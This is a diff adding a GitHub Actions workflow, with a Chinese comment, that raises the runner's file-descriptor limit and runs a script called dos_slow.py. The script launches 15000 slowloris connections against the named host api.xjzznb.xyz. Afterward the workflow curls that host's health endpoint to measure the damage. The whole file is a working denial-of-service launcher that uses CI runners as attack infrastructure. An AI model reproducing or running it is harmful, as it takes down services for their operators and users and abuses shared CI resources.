@@ -1,0 +1,25 @@
+name: dislow2
+
+# 诊断: 提高 runner 文件描述符上限后, 单 runner 能否开到 15000+ 条 slowloris 连接
+on:
+  workflow_dispatch:
+    inputs:
+      conns:
+        default: "15000"
+      duration:
+        default: "30"
+
+jobs:
+  slow2:
+    runs-on: ubuntu-latest
+    timeout-minutes: 10
+    steps:
+      - uses: actions/checkout@v4
+      - name: slowloris high-conns diag
+        run: |
+          echo "nofile_before=$(ulimit -n)"
+          ulimit -n 200000 || true
+          echo "nofile_after=$(ulimit -n)"
+          python3 dos_slow.py --host api.xjzznb.xyz --port 80 --conns "${{ inputs.conns }}" --duration "${{ inputs.duration }}" --drip 8
+          echo "== after =="
+          for i in 1 2 3; do curl -s -m 8 -o /dev/null -w "health %{http_code} %{time_total}s\n" https://api.xjzznb.xyz/health; done
